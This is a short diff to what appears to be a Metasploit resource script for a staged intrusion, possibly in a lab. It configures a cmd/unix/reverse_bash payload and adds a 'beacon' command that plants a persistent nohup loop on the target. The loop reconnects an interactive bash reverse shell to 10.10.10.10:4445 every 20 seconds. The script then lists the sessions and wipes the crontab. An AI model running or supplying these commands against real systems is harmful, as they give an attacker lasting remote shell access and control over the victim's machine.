@@ -42,8 +42,11 @@ set PAYLOAD cmd/unix/reverse_bash
 set LPORT 4445
 set ExitOnSession false
 exploit -j
-sleep 170
-echo === stage 5c the session that opened by itself ===
+sleep 20
+echo === stage 5b beacon: a persistent loop on the target ===
+sessions -C "nohup bash -c 'while true; do bash -i >& /dev/tcp/10.10.10.10/4445 0>&1; sleep 20; done' >/dev/null 2>&1 &"
+sleep 150
+echo === stage 5c the channel that opened by itself ===
 sessions -l
 sessions -C "crontab -r; crontab -l"
 spool off
